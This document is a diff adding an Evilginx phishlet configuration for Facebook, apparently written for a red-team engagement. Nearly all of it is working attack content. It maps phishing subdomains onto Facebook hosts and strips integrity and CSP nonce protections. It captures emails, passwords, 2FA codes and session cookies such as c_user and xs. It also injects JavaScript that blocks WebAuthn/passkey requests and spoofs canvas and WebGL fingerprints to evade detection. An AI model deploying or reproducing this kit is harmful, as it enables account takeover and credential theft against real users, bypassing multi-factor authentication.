@@ -1,0 +1,198 @@
+min_ver: '3.0.0'
+author: '0fukuAkz'
+
+# Facebook OAuth/Session Phishlet
+# Captures: email, password, 2FA codes, session cookies (c_user + xs)
+# Bypasses: FIDO2/WebAuthn, SMS 2FA, authenticator app codes
+# Engagement: SOW-2026-001 (0fuku.org red team assessment)
+
+proxy_hosts:
+  # Main Facebook login (desktop)
+  - {phish_sub: 'facebook', orig_sub: 'www', domain: 'facebook.com', session: true, is_landing: true, auto_filter: true}
+  
+  # Mobile Facebook login
+  - {phish_sub: 'mfb', orig_sub: 'm', domain: 'facebook.com', session: true, is_landing: false, auto_filter: true}
+  
+  # Facebook CDN (static assets, scripts, images)
+  - {phish_sub: 'staticxx', orig_sub: 'static.xx', domain: 'fbcdn.net', session: false, is_landing: false, auto_filter: true}
+  - {phish_sub: 'static', orig_sub: 'static', domain: 'facebook.com', session: false, is_landing: false, auto_filter: true}
+  
+  # Facebook API endpoints (graph, edge)
+  - {phish_sub: 'graph', orig_sub: 'graph', domain: 'facebook.com', session: true, is_landing: false, auto_filter: true}
+  - {phish_sub: 'edge', orig_sub: 'edge', domain: 'facebook.com', session: true, is_landing: false, auto_filter: true}
+  
+  # Facebook uploads/assets
+  - {phish_sub: 'upload', orig_sub: 'upload', domain: 'facebook.com', session: false, is_landing: false, auto_filter: true}
+  - {phish_sub: 'scontent', orig_sub: 'scontent', domain: 'xx.fbcdn.net', session: false, is_landing: false, auto_filter: true}
+
+sub_filters:
+  # Desktop Facebook (www.facebook.com)
+  # Strip SRI integrity attributes (auto_filter modifies JS/CSS, breaking hashes)
+  - {triggers_on: 'www.facebook.com', orig_sub: 'www', domain: 'facebook.com', search: ' integrity="[^"]*"', replace: '', mimes: ['text/html']}
+  - {triggers_on: 'www.facebook.com', orig_sub: 'www', domain: 'facebook.com', search: " integrity='[^']*'", replace: '', mimes: ['text/html']}
+  
+  # Strip CSP nonces (proxy strips CSP header; nonces become unnecessary)
+  - {triggers_on: 'www.facebook.com', orig_sub: 'www', domain: 'facebook.com', search: ' nonce="[^"]*"', replace: '', mimes: ['text/html']}
+  - {triggers_on: 'www.facebook.com', orig_sub: 'www', domain: 'facebook.com', search: " nonce='[^']*'", replace: '', mimes: ['text/html']}
+  
+  # Rewrite CDN and API references from desktop pages
+  - {triggers_on: 'www.facebook.com', orig_sub: 'static.xx', domain: 'fbcdn.net', search: 'https://{hostname}', replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript']}
+  - {triggers_on: 'www.facebook.com', orig_sub: 'static', domain: 'facebook.com', search: 'https://{hostname}', replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript']}
+  - {triggers_on: 'www.facebook.com', orig_sub: 'graph', domain: 'facebook.com', search: 'https://{hostname}', replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript']}
+  - {triggers_on: 'www.facebook.com', orig_sub: 'm', domain: 'facebook.com', search: 'https://{hostname}', replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript']}
+  
+  # Mobile Facebook (m.facebook.com)
+  # Strip SRI and nonces on mobile pages
+  - {triggers_on: 'm.facebook.com', orig_sub: 'm', domain: 'facebook.com', search: ' integrity="[^"]*"', replace: '', mimes: ['text/html']}
+  - {triggers_on: 'm.facebook.com', orig_sub: 'm', domain: 'facebook.com', search: " integrity='[^']*'", replace: '', mimes: ['text/html']}
+  - {triggers_on: 'm.facebook.com', orig_sub: 'm', domain: 'facebook.com', search: ' nonce="[^"]*"', replace: '', mimes: ['text/html']}
+  - {triggers_on: 'm.facebook.com', orig_sub: 'm', domain: 'facebook.com', search: " nonce='[^']*'", replace: '', mimes: ['text/html']}
+  
+  # Rewrite CDN references from mobile pages
+  - {triggers_on: 'm.facebook.com', orig_sub: 'static.xx', domain: 'fbcdn.net', search: 'https://{hostname}', replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript']}
+  - {triggers_on: 'm.facebook.com', orig_sub: 'static', domain: 'facebook.com', search: 'https://{hostname}', replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript']}
+  - {triggers_on: 'm.facebook.com', orig_sub: 'www', domain: 'facebook.com', search: 'https://{hostname}', replace: 'https://{hostname}', mimes: ['text/html', 'application/json', 'application/javascript', 'text/javascript']}
+
+# Authentication cookies to capture
+auth_tokens:
+  # Critical session cookies (both required for authenticated access)
+  # Additional session/tracking cookies
+  - domain: '.facebook.com'
+    keys: ['c_user', 'xs', 'datr', 'sb', 'fr', 'presence', 'wd']
+
+# Credential capture from POST bodies
+credentials:
+  username:
+    key: 'email'
+    search: '(.*)'
+    type: 'post'
+  
+  password:
+    key: 'pass'
+    search: '(.*)'
+    type: 'post'
+  
+  custom:
+    # 2FA approval code (SMS or authenticator app)
+    - key: 'approvals_code'
+      search: '(.*)'
+      type: 'post'
+    
+    # Security checkpoint responses
+    - key: 'submit[Continue]'
+      search: '(.*)'
+      type: 'post'
+    
+    # Login attempts tracking
+    - key: 'login_source'
+      search: '(.*)'
+      type: 'post'
+
+# URLs that indicate successful authentication
+auth_urls:
+  - '/login/'
+  - '/checkpoint/'
+  - '/home.php'
+  - '/\?sk=h_chr'
+  - '^https://www\.facebook\.com/$'
+
+# FIDO2/WebAuthn bypass injection
+js_inject:
+  - trigger_domains: ['www.facebook.com']
+    trigger_paths: ['/login/', '/checkpoint/']
+    trigger_params: []
+    script: |
+      (function() {
+        'use strict';
+        
+        // FIDO2/WebAuthn downgrade: block navigator.credentials.get() to force password flow
+        if (window.PublicKeyCredential) {
+          console.log('[Evilginx] Blocking FIDO2/WebAuthn credential request');
+          
+          // Override navigator.credentials.get to reject passkey requests
+          const originalGet = navigator.credentials.get;
+          navigator.credentials.get = function(options) {
+            if (options && options.publicKey) {
+              console.log('[Evilginx] Intercepted WebAuthn request, returning NotAllowedError');
+              return Promise.reject(new DOMException(
+                'The operation either timed out or was not allowed.',
+                'NotAllowedError'
+              ));
+            }
+            return originalGet.apply(this, arguments);
+          };
+          
+          // Block PassKey availability check
+          if (PublicKeyCredential.isUserVerifyingPlatformAuthenticatorAvailable) {
+            PublicKeyCredential.isUserVerifyingPlatformAuthenticatorAvailable = function() {
+              return Promise.resolve(false);
+            };
+          }
+          
+          // Block conditional UI for passkeys
+          if (PublicKeyCredential.isConditionalMediationAvailable) {
+            PublicKeyCredential.isConditionalMediationAvailable = function() {
+              return Promise.resolve(false);
+            };
+          }
+        }
+        
+        // Block Facebook's device fingerprinting for anomaly detection
+        try {
+          // Spoof consistent canvas fingerprint
+          const originalToDataURL = HTMLCanvasElement.prototype.toDataURL;
+          HTMLCanvasElement.prototype.toDataURL = function() {
+            const context = this.getContext('2d');
+            if (context) {
+              // Add noise to prevent fingerprinting
+              const imageData = context.getImageData(0, 0, this.width, this.height);
+              for (let i = 0; i < imageData.data.length; i += 4) {
+                imageData.data[i] = imageData.data[i] ^ 1;  // Slight XOR noise
+              }
+              context.putImageData(imageData, 0, 0);
+            }
+            return originalToDataURL.apply(this, arguments);
+          };
+        } catch (e) {
+          console.log('[Evilginx] Canvas fingerprint spoof failed:', e);
+        }
+        
+        // Spoof WebGL fingerprinting
+        try {
+          const getParameter = WebGLRenderingContext.prototype.getParameter;
+          WebGLRenderingContext.prototype.getParameter = function(parameter) {
+            if (parameter === 37445) {  // UNMASKED_VENDOR_WEBGL
+              return 'Intel Inc.';
+            }
+            if (parameter === 37446) {  // UNMASKED_RENDERER_WEBGL
+              return 'Intel Iris OpenGL Engine';
+            }
+            return getParameter.apply(this, arguments);
+          };
+        } catch (e) {
+          console.log('[Evilginx] WebGL fingerprint spoof failed:', e);
+        }
+        
+        console.log('[Evilginx] Facebook phishlet JS injection complete');
+      })();
+
+# Force password login over FIDO2 in JSON responses
+force_post:
+  - path: '/login/device-based/regular/login/'
+    search:
+      - key: 'prefill_contact_point'
+        search: '.*'
+    force:
+      - key: 'prefill_contact_point'
+        value: ''
+    type: 'post'
+
+# Post-capture redirect (after session is captured)
+landing_path:
+  - '/login/'
+  - '/checkpoint/'
+
+# Primary login URL
+login:
+  domain: 'www.facebook.com'
+  path: '/login/'
